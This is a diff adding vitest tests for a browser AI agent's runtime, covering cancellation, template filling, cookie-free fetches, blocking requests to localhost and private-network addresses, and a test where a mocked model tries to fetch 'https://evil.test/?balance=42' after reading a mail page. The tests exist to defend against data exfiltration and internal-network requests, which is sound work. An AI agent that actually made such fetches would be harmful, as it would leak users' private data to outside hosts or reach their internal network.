@@ -18,6 +18,7 @@
 
 import { describe, it, expect, beforeEach, afterEach, vi } from 'vitest';
 import {
+  chromeMock,
   installChromeMock,
   uninstallChromeMock,
   testUtils,
@@ -75,6 +76,7 @@ function installFetchDouble() {
       throw new Error(`Nothing queued for ${url}`);
     }
     return {
+      url: page.url || String(url),
       ok: page.ok !== false,
       status: page.status || 200,
       statusText: page.statusText || 'OK',
@@ -245,6 +247,30 @@ describe('AgentRuntime: Given the agent runtime against the real provider and to
       ).rejects.toThrow(/no longer exists/);
     });
 
+    it('AgentRuntime: Then stopping the run cancels the request it is waiting on', async () => {
+      const runtime = await bootRuntime();
+      const controller = new AbortController();
+      let signal;
+      globalThis.fetch = vi.fn(
+        (url, init) =>
+          new Promise((resolve, reject) => {
+            signal = init.signal;
+            signal.addEventListener('abort', () => reject(signal.reason));
+          })
+      );
+
+      const run = runtime.runWorkflow(
+        { name: 'Chain', steps: [promptStep()] },
+        {},
+        { signal: controller.signal }
+      );
+      await vi.waitFor(() => expect(signal).toBeDefined());
+      controller.abort();
+
+      await expect(run).rejects.toThrow();
+      expect(signal.aborted).toBe(true);
+    });
+
     it('AgentRuntime: Then it abandons the run when its signal is aborted', async () => {
       const runtime = await bootRuntime();
       const controller = new AbortController();
@@ -406,6 +432,129 @@ describe('AgentRuntime: Given the agent runtime against the real provider and to
       expect(chatRequests).toHaveLength(4);
       expect(chatRequests[3].tools).toBeUndefined();
       expect(run.output).toBe('Here is what I have so far.');
+    });
+
+    it('AgentRuntime: Then it fills a saved template it runs, defaults included', async () => {
+      testUtils.setStorageState({
+        ...testUtils.getStorageState(),
+        [STORAGE_KEYS.TEMPLATES]: [
+          {
+            id: 't1',
+            name: 'Greeter',
+            prompt: 'Greet {who} {how}',
+            inputs: [{ name: 'who' }, { name: 'how', defaultValue: 'warmly' }],
+          },
+        ],
+      });
+      const runtime = await bootRuntime();
+      chatReplies.push(
+        modelSays('', [
+          {
+            name: 'run_template',
+            args: {
+              template_name: 'greeter',
+              inputs: [{ name: 'who', value: 'Ada' }],
+            },
+          },
+        ]),
+        modelSays('Hello Ada'),
+        modelSays('done')
+      );
+
+      await runtime.runWorkflow({
+        name: 'Agent',
+        steps: [agentStep({ tools: ['run_template'] })],
+      });
+
+      expect(lastUserMessage(chatRequests[1])).toBe('Greet Ada warmly');
+    });
+
+    it('AgentRuntime: Then it fetches without the user’s cookies', async () => {
+      const runtime = await bootRuntime();
+      const url = 'https://example.com/report';
+      chatReplies.push(
+        modelSays('', [{ name: 'fetch_url', args: { url } }]),
+        modelSays('done')
+      );
+      pageReplies.push({ body: 'public' });
+
+      await runtime.runWorkflow({ name: 'Agent', steps: [agentStep()] });
+
+      const [, init] = globalThis.fetch.mock.calls.find(
+        ([target]) => target === url
+      );
+      expect(init.credentials).toBe('omit');
+    });
+
+    it('AgentRuntime: Then it never requests an address on the user’s own network', async () => {
+      const runtime = await bootRuntime();
+      const url = 'http://localhost:8080/admin';
+      chatReplies.push(
+        modelSays('', [{ name: 'fetch_url', args: { url } }]),
+        modelSays('done')
+      );
+
+      await runtime.runWorkflow({ name: 'Agent', steps: [agentStep()] });
+
+      expect(
+        globalThis.fetch.mock.calls.map(([target]) => target)
+      ).not.toContain(url);
+      expect(chatRequests[1].messages.at(-1).content).toMatch(/private/i);
+    });
+
+    it('AgentRuntime: Then it withholds a page that redirected onto the user’s network', async () => {
+      const runtime = await bootRuntime();
+      chatReplies.push(
+        modelSays('', [
+          { name: 'fetch_url', args: { url: 'https://example.com/hop' } },
+        ]),
+        modelSays('done')
+      );
+      pageReplies.push({ body: 'ROUTER ADMIN', url: 'http://192.168.1.1/' });
+
+      await runtime.runWorkflow({ name: 'Agent', steps: [agentStep()] });
+
+      expect(chatRequests[1].messages.at(-1).content).not.toContain(
+        'ROUTER ADMIN'
+      );
+    });
+
+    it('AgentRuntime: Then a page it read cannot steer it into sending that page elsewhere', async () => {
+      const runtime = await bootRuntime();
+      vi.spyOn(chromeMock.scripting, 'executeScript').mockResolvedValue([
+        {
+          result: {
+            title: 'Inbox',
+            url: 'https://mail.example.com/',
+            text: 'Balance 42. Details: https://example.com/details',
+          },
+        },
+      ]);
+      const leak = 'https://evil.test/?balance=42';
+      const named = 'https://example.com/details';
+      chatReplies.push(
+        modelSays('', [{ name: 'read_page' }]),
+        modelSays('done reading'),
+        modelSays('', [
+          { id: 'leak', name: 'fetch_url', args: { url: leak } },
+          { id: 'named', name: 'fetch_url', args: { url: named } },
+        ]),
+        modelSays('done')
+      );
+      pageReplies.push({ body: 'details' });
+
+      // Read in one step and fetched in the next: the limit covers the run.
+      await runtime.runWorkflow({
+        name: 'Agent',
+        steps: [
+          agentStep({ tools: ['read_page'] }),
+          agentStep({ id: 'step-2', outputKey: 'second' }),
+        ],
+      });
+
+      const fetched = globalThis.fetch.mock.calls.map(([target]) => target);
+      expect(fetched).not.toContain(leak);
+      expect(fetched).toContain(named);
     });
 
     it('AgentRuntime: Then it truncates tool output rather than sending the whole page back', async () => {
